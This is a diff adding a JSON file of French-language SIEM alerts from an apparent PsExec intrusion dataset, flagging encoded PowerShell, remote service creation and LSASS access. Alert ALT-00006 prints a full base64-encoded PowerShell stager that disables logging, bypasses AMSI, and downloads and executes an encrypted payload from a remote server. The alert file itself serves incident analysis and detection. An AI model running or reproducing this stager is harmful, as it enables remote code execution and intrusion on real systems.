@@ -1,0 +1,266 @@
+[
+  {
+    "alert_id": "ALT-00001",
+    "timestamp": "2020-09-20T16:16:10.376000+00:00",
+    "title": "PowerShell encodé ou obfusqué",
+    "severity": "haute",
+    "host": "wec.internal.cloudapp.net",
+    "user": null,
+    "source": "R-ENCPS",
+    "raw": {
+      "rule_id": "R-ENCPS",
+      "event_id": 800,
+      "process": null,
+      "command_line": null,
+      "target_image": null
+    },
+    "evidence_event_uids": [
+      "E-incident_psexec-000023",
+      "E-incident_psexec-000025",
+      "E-incident_psexec-000027",
+      "E-incident_psexec-000028",
+      "E-incident_psexec-000030",
+      "E-incident_psexec-000031",
+      "E-incident_psexec-000033",
+      "E-incident_psexec-000089",
+      "E-incident_psexec-000091",
+      "E-incident_psexec-000092",
+      "E-incident_psexec-000095",
+      "E-incident_psexec-000096",
+      "E-incident_psexec-000098",
+      "E-incident_psexec-000100"
+    ],
+    "description": "PowerShell encodé ou obfusqué | hôte=wec.internal.cloudapp.net | EventID=800"
+  },
+  {
+    "alert_id": "ALT-00002",
+    "timestamp": "2020-09-20T16:16:20.447000+00:00",
+    "title": "PowerShell encodé ou obfusqué",
+    "severity": "haute",
+    "host": "wec.internal.cloudapp.net",
+    "user": null,
+    "source": "R-ENCPS",
+    "raw": {
+      "rule_id": "R-ENCPS",
+      "event_id": 800,
+      "process": null,
+      "command_line": null,
+      "target_image": null
+    },
+    "evidence_event_uids": [
+      "E-incident_psexec-000125",
+      "E-incident_psexec-000127",
+      "E-incident_psexec-000128",
+      "E-incident_psexec-000130",
+      "E-incident_psexec-000132",
+      "E-incident_psexec-000133",
+      "E-incident_psexec-000136",
+      "E-incident_psexec-000237",
+      "E-incident_psexec-000238",
+      "E-incident_psexec-000239",
+      "E-incident_psexec-000241",
+      "E-incident_psexec-000242",
+      "E-incident_psexec-000243",
+      "E-incident_psexec-000247"
+    ],
+    "description": "PowerShell encodé ou obfusqué | hôte=wec.internal.cloudapp.net | EventID=800"
+  },
+  {
+    "alert_id": "ALT-00003",
+    "timestamp": "2020-09-20T16:16:30.569000+00:00",
+    "title": "PowerShell encodé ou obfusqué",
+    "severity": "haute",
+    "host": "wec.internal.cloudapp.net",
+    "user": null,
+    "source": "R-ENCPS",
+    "raw": {
+      "rule_id": "R-ENCPS",
+      "event_id": 800,
+      "process": null,
+      "command_line": null,
+      "target_image": null
+    },
+    "evidence_event_uids": [
+      "E-incident_psexec-000292",
+      "E-incident_psexec-000293",
+      "E-incident_psexec-000294",
+      "E-incident_psexec-000295",
+      "E-incident_psexec-000296",
+      "E-incident_psexec-000299",
+      "E-incident_psexec-000302",
+      "E-incident_psexec-000327",
+      "E-incident_psexec-000328",
+      "E-incident_psexec-000329",
+      "E-incident_psexec-000331",
+      "E-incident_psexec-000333",
+      "E-incident_psexec-000334",
+      "E-incident_psexec-000337"
+    ],
+    "description": "PowerShell encodé ou obfusqué | hôte=wec.internal.cloudapp.net | EventID=800"
+  },
+  {
+    "alert_id": "ALT-00004",
+    "timestamp": "2020-09-20T16:16:40.749000+00:00",
+    "title": "PowerShell encodé ou obfusqué",
+    "severity": "haute",
+    "host": "wec.internal.cloudapp.net",
+    "user": null,
+    "source": "R-ENCPS",
+    "raw": {
+      "rule_id": "R-ENCPS",
+      "event_id": 800,
+      "process": null,
+      "command_line": null,
+      "target_image": null
+    },
+    "evidence_event_uids": [
+      "E-incident_psexec-000549",
+      "E-incident_psexec-000550",
+      "E-incident_psexec-000551",
+      "E-incident_psexec-000553",
+      "E-incident_psexec-000554",
+      "E-incident_psexec-000556",
+      "E-incident_psexec-000557",
+      "E-incident_psexec-000766",
+      "E-incident_psexec-000767",
+      "E-incident_psexec-000769",
+      "E-incident_psexec-000770",
+      "E-incident_psexec-000771",
+      "E-incident_psexec-000774",
+      "E-incident_psexec-000776"
+    ],
+    "description": "PowerShell encodé ou obfusqué | hôte=wec.internal.cloudapp.net | EventID=800"
+  },
+  {
+    "alert_id": "ALT-00005",
+    "timestamp": "2020-09-20T16:16:50.920000+00:00",
+    "title": "PowerShell encodé ou obfusqué",
+    "severity": "haute",
+    "host": "wec.internal.cloudapp.net",
+    "user": null,
+    "source": "R-ENCPS",
+    "raw": {
+      "rule_id": "R-ENCPS",
+      "event_id": 800,
+      "process": null,
+      "command_line": null,
+      "target_image": null
+    },
+    "evidence_event_uids": [
+      "E-incident_psexec-000833",
+      "E-incident_psexec-000834",
+      "E-incident_psexec-000835",
+      "E-incident_psexec-000837",
+      "E-incident_psexec-000838",
+      "E-incident_psexec-000839",
+      "E-incident_psexec-000841",
+      "E-incident_psexec-000901",
+      "E-incident_psexec-000902",
+      "E-incident_psexec-000903",
+      "E-incident_psexec-000905",
+      "E-incident_psexec-000907",
+      "E-incident_psexec-000908",
+      "E-incident_psexec-000911",
+      "E-incident_psexec-000913",
+      "E-incident_psexec-000915",
+      "E-incident_psexec-000916",
+      "E-incident_psexec-000917",
+      "E-incident_psexec-000919",
+      "E-incident_psexec-000921",
+      "E-incident_psexec-000922",
+      "E-incident_psexec-000923",
+      "E-incident_psexec-000926",
+      "E-incident_psexec-000929",
+      "E-incident_psexec-001152",
+      "E-incident_psexec-001188",
+      "E-incident_psexec-001193"
+    ],
+    "description": "PowerShell encodé ou obfusqué | hôte=wec.internal.cloudapp.net | EventID=800"
+  },
+  {
+    "alert_id": "ALT-00006",
+    "timestamp": "2020-09-20T16:16:58.214000+00:00",
+    "title": "Création ou exécution de service distant",
+    "severity": "haute",
+    "host": "wec.internal.cloudapp.net",
+    "user": "pgustavo",
+    "source": "R-PSEXEC",
+    "raw": {
+      "rule_id": "R-PSEXEC",
+      "event_id": 4697,
+      "process": null,
+      "command_line": "%COMSPEC% /C start /b C:\\Windows\\System32\\WindowsPowershell\\v1.0\\powershell -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0ALgBBAFMAcwBlAE0AQgBsAHkALgBHAEUAVABUAFkAcABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZwBlAG0AZQBuAHQALgBBAHUAdABvAG0AYQB0AGkAbwBuAC4AVQB0AGkAbABzACcAKQAuACIARwBFAHQARgBJAEUAYABsAGQAIgAoACcAYwBhAGMAaABlAGQARwByAG8AdQBwAFAAbwBsAGkAYwB5AFMAZQB0AHQAaQBuAGcAcwAnACwAJwBOACcAKwAnAG8AbgBQAHUAYgBsAGkAYwAsAFMAdABhAHQAaQBjACcAKQA7AEkARgAoACQANAAzAEQARQAyACkAewAkADcAMQAyAEQAQgA9ACQANAAzAEQARQAyAC4ARwBlAHQAVgBhAEwAdQBFACgAJABOAHUAbABsACkAOwBJAGYAKAAkADcAMQAyAEQAQgBbACcAUwBjAHIAaQBwAHQAQgAnACsAJwBsAG8AYwBrAEwAbwBnAGcAaQBuAGcAJwBdACkAewAkADcAMQAyAGQAQgBbACcAUwBjAHIAaQBwAHQAQgAnACsAJwBsAG8AYwBrAEwAbwBnAGcAaQBuAGcAJwBdAFsAJwBFAG4AYQBiAGwAZQBTAGMAcgBpAHAAdABCACcAKwAnAGwAbwBjAGsATABvAGcAZwBpAG4AZwAnAF0APQAwADsAJAA3ADEAMgBEAEIAWwAnAFMAYwByAGkAcAB0AEIAJwArACcAbABvAGMAawBMAG8AZwBnAGkAbgBnACcAXQBbACcARQBuAGEAYgBsAGUAUwBjAHIAaQBwAHQAQgBsAG8AYwBrAEkAbgB2AG8AYwBhAHQAaQBvAG4ATABvAGcAZwBpAG4AZwAnAF0APQAwAH0AJABWAEEAbAA9AFsAQwBvAEwATABFAEMAVABJAE8AbgBzAC4ARwBlAG4AZQByAGkAYwAuAEQASQBDAHQASQBPAG4AYQByAHkAWwBzAHQAcgBpAG4ARwAsAFMAeQBzAHQAZQBNAC4ATwBCAEoARQBDAHQAXQBdADoAOgBOAGUAdwAoACkAOwAkAHYAQQBsAC4AQQBkAGQAKAAnAEUAbgBhAGIAbABlAFMAYwByAGkAcAB0AEIAJwArACcAbABvAGMAawBMAG8AZwBnAGkAbgBnACcALAAwACkAOwAkAFYAQQBsAC4AQQBEAGQAKAAnAEUAbgBhAGIAbABlAFMAYwByAGkAcAB0AEIAbABvAGMAawBJAG4AdgBvAGMAYQB0AGkAbwBuAEwAbwBnAGcAaQBuAGcAJwAsADAAKQA7ACQANwAxADIAZABCAFsAJwBIAEsARQBZAF8ATABPAEMAQQBMAF8ATQBBAEMASABJAE4ARQBcAFMAbwBmAHQAdwBhAHIAZQBcAFAAbwBsAGkAYwBpAGUAcwBcAE0AaQBjAHIAbwBzAG8AZgB0AFwAVwBpAG4AZABvAHcAcwBcAFAAbwB3AGUAcgBTAGgAZQBsAGwAXABTAGMAcgBpAHAAdABCACcAKwAnAGwAbwBjAGsATABvAGcAZwBpAG4AZwAnAF0APQAkAFYAYQBMAH0ARQBMAHMARQB7AFsAUwBDAFIAaQBQAFQAQgBMAG8AQwBrAF0ALgAiAEcARQBUAEYAaQBlAGAATABkACIAKAAnAHMAaQBnAG4AYQB0AHUAcgBlAHMAJwAsACcATgAnACsAJwBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkALgBTAEUAVABWAEEATAB1AEUAKAAkAE4AdQBsAGwALAAoAE4ARQB3AC0ATwBCAEoARQBDAFQAIABDAE8AbABsAEUAYwBUAGkATwBOAHMALgBHAGUAbgBFAFIASQBDAC4ASABBAHMAaABTAGUAdABbAFMAdABSAGkAbgBnAF0AKQApAH0AJABSAGUAZgA9AFsAUgBFAEYAXQAuAEEAcwBzAEUATQBiAGwAeQAuAEcAZQB0AFQAeQBwAGUAKAAnAFMAeQBzAHQAZQBtAC4ATQBhAG4AYQBnAGUAbQBlAG4AdAAuAEEAdQB0AG8AbQBhAHQAaQBvAG4ALgBBAG0AcwBpACcAKwAnAFUAdABpAGwAcwAnACkAOwAkAFIAZQBmAC4ARwBlAHQARgBpAGUAbABEACgAJwBhAG0AcwBpAEkAbgBpAHQARgAnACsAJwBhAGkAbABlAGQAJwAsACcATgBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkALgBTAEUAdABWAEEATAB1AGUAKAAkAE4AVQBMAEwALAAkAHQAUgBVAGUAKQA7AH0AOwBbAFMAeQBTAFQAZQBtAC4ATgBFAHQALgBTAEUAUgB2AGkAYwBFAFAAbwBJAG4AdABNAEEATgBBAGcARQBSAF0AOgA6AEUAWABwAGUAYwB0ADEAMAAwAEMAbwBOAHQASQBuAHUARQA9ADAAOwAkADgAZgA1AEIAOQA9AE4ARQBXAC0ATwBiAGoAZQBjAHQAIABTAFkAUwBUAGUATQAuAE4AZQB0AC4AVwBFAEIAQwBsAEkAZQBOAFQAOwAkAHUAPQAnAE0AbwB6AGkAbABsAGEALwA1AC4AMAAgACgAVwBpAG4AZABvAHcAcwAgAE4AVAAgADYALgAxADsAIABXAE8AVwA2ADQAOwAgAFQAcgBpAGQAZQBuAHQALwA3AC4AMAA7ACAAcgB2ADoAMQAxAC4AMAApACAAbABpAGsAZQAgAEcAZQBjAGsAbwAnADsAJABzAGUAcgA9ACQAKABbAFQARQBYAHQALgBFAG4AYwBPAGQASQBOAEcAXQA6ADoAVQBOAGkAYwBPAEQARQAuAEcARQBUAFMAVAByAGkAbgBnACgAWwBDAG8AbgBWAEUAcgB0AF0AOgA6AEYAcgBvAE0AQgBBAFMAZQA2ADQAUwB0AHIAaQBuAEcAKAAnAGEAQQBCADAAQQBIAFEAQQBjAEEAQQA2AEEAQwA4AEEATAB3AEEAeABBAEQAQQBBAEwAZwBBAHgAQQBEAEEAQQBMAGcAQQB4AEEARABBAEEATABnAEEAMQBBAEEAPQA9ACcAKQApACkAOwAkAHQAPQAnAC8AbgBlAHcAcwAuAHAAaABwACcAOwAkADgAZgA1AEIAOQAuAEgAZQBhAEQAZQByAFMALgBBAEQAZAAoACcAVQBzAGUAcgAtAEEAZwBlAG4AdAAnACwAJAB1ACkAOwAkADgAZgA1AGIAOQAuAFAAcgBPAHgAWQA9AFsAUwB5AHMAVABlAE0ALgBOAEUAdAAuAFcAZQBiAFIAZQBRAFUARQBzAHQAXQA6ADoARABlAGYAYQBVAEwAdABXAGUAYgBQAFIATwB4AFkAOwAkADgARgA1AGIAOQAuAFAAcgBPAFgAeQAuAEMAcgBFAGQAZQBOAHQAaQBhAGwAcwAgAD0AIABbAFMAWQBTAHQAZQBtAC4ATgBlAHQALgBDAFIAZQBEAGUATgBUAEkAQQBsAEMAYQBDAEgAZQBdADoAOgBEAGUAZgBhAHUAbAB0AE4ARQBUAHcATwByAGsAQwByAEUARABFAE4AVABpAGEAbABzADsAJABTAGMAcgBpAHAAdAA6AFAAcgBvAHgAeQAgAD0AIAAkADgAZgA1AGIAOQAuAFAAcgBvAHgAeQA7ACQASwA9AFsAUwBZAFMAdABFAG0ALgBUAGUAeABUAC4ARQBuAGMAbwBEAEkAbgBHAF0AOgA6AEEAUwBDAEkASQAuAEcAZQBUAEIAeQBUAGUAcwAoACcAMABdAHIAWAAzAFkANAA6ACgAKQBKAGMAaABBAEsAawBSADcAVgBnACsAWwAvAFUAcAA5ADIAdABtAEcAUQB2ACcAKQA7ACQAUgA9AHsAJABEACwAJABLAD0AJABBAFIARwBTADsAJABTAD0AMAAuAC4AMgA1ADUAOwAwAC4ALgAyADUANQB8ACUAewAkAEoAPQAoACQASgArACQAUwBbACQAXwBdACsAJABLAFsAJABfACUAJABLAC4AQwBPAFUATgB0AF0AKQAlADIANQA2ADsAJABTAFsAJABfAF0ALAAkAFMAWwAkAEoAXQA9ACQAUwBbACQASgBdACwAJABTAFsAJABfAF0AfQA7ACQARAB8ACUAewAkAEkAPQAoACQASQArADEAKQAlADIANQA2ADsAJABIAD0AKAAkAEgAKwAkAFMAWwAkAEkAXQApACUAMgA1ADYAOwAkAFMAWwAkAEkAXQAsACQAUwBbACQASABdAD0AJABTAFsAJABIAF0ALAAkAFMAWwAkAEkAXQA7ACQAXwAtAGIAWABPAFIAJABTAFsAKAAkAFMAWwAkAEkAXQArACQAUwBbACQASABdACkAJQAyADUANgBdAH0AfQA7ACQAOABmADUAQgA5AC4ASABlAGEARABFAFIAUwAuAEEAZABEACgAIgBDAG8AbwBrAGkAZQAiACwAIgB1AG8AUwBXAG8AaABuAGwAQwBZAGwAZgA9AFAARgBqAE4AMQBIAHAAcgAyAE4ANwBiAGEAZgBlAGMAdwBXAC8ARwBiAG8AUwBNAHoAZwA0AD0AIgApADsAJABEAGEAdABBAD0AJAA4AGYANQBCADkALgBEAE8AVwBuAGwATwBhAGQARABBAFQAQQAoACQAcwBFAHIAKwAkAHQAKQA7ACQAaQBWAD0AJABEAEEAVABhAFsAMAAuAC4AMwBdADsAJABEAEEAdABBAD0AJABEAEEAdABBAFsANAAuAC4AJABEAEEAdABhAC4AbABlAE4ARwB0AEgAXQA7AC0AagBvAEkATgBbAEMASABhAFIAWwBdAF0AKAAmACAAJABSACAAJABkAGEAdABhACAAKAAkAEkAVgArACQASwApACkAfABJAEUAWAA=",
+      "target_image": null
+    },
+    "evidence_event_uids": [
+      "E-incident_psexec-001152",
+      "E-incident_psexec-001188",
+      "E-incident_psexec-001193"
+    ],
+    "description": "Création ou exécution de service distant | hôte=wec.internal.cloudapp.net | EventID=4697 | commande=%COMSPEC% /C start /b C:\\Windows\\System32\\WindowsPowershell\\v1.0\\powershell -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0"
+  },
+  {
+    "alert_id": "ALT-00007",
+    "timestamp": "2020-09-20T16:17:03.996000+00:00",
+    "title": "Accès suspect au processus LSASS",
+    "severity": "critique",
+    "host": "wec.internal.cloudapp.net",
+    "user": "SYSTEM",
+    "source": "R-LSASS",
+    "raw": {
+      "rule_id": "R-LSASS",
+      "event_id": 10,
+      "process": "C:\\windows\\system32\\svchost.exe",
+      "command_line": null,
+      "target_image": "C:\\windows\\system32\\lsass.exe"
+    },
+    "evidence_event_uids": [
+      "E-incident_psexec-001194",
+      "E-incident_psexec-001195"
+    ],
+    "description": "Accès suspect au processus LSASS | hôte=wec.internal.cloudapp.net | EventID=10 | processus=C:\\windows\\system32\\svchost.exe | cible=C:\\windows\\system32\\lsass.exe"
+  },
+  {
+    "alert_id": "ALT-00008",
+    "timestamp": "2020-09-20T16:17:25.432000+00:00",
+    "title": "Accès suspect au processus LSASS",
+    "severity": "critique",
+    "host": "wec.internal.cloudapp.net",
+    "user": "SYSTEM",
+    "source": "R-LSASS",
+    "raw": {
+      "rule_id": "R-LSASS",
+      "event_id": 10,
+      "process": "C:\\windows\\system32\\svchost.exe",
+      "command_line": null,
+      "target_image": "C:\\windows\\system32\\lsass.exe"
+    },
+    "evidence_event_uids": [
+      "E-incident_psexec-001196"
+    ],
+    "description": "Accès suspect au processus LSASS | hôte=wec.internal.cloudapp.net | EventID=10 | processus=C:\\windows\\system32\\svchost.exe | cible=C:\\windows\\system32\\lsass.exe"
+  },
+  {
+    "alert_id": "ALT-00009",
+    "timestamp": "2020-09-20T16:18:21.454000+00:00",
+    "title": "Accès suspect au processus LSASS",
+    "severity": "critique",
+    "host": "wec.internal.cloudapp.net",
+    "user": "SYSTEM",
+    "source": "R-LSASS",
+    "raw": {
+      "rule_id": "R-LSASS",
+      "event_id": 10,
+      "process": "C:\\windows\\system32\\svchost.exe",
+      "command_line": null,
+      "target_image": "C:\\windows\\system32\\lsass.exe"
+    },
+    "evidence_event_uids": [
+      "E-incident_psexec-001197",
+      "E-incident_psexec-001198",
+      "E-incident_psexec-001199",
+      "E-incident_psexec-001200"
+    ],
+    "description": "Accès suspect au processus LSASS | hôte=wec.internal.cloudapp.net | EventID=10 | processus=C:\\windows\\system32\\svchost.exe | cible=C:\\windows\\system32\\lsass.exe"
+  }
+]
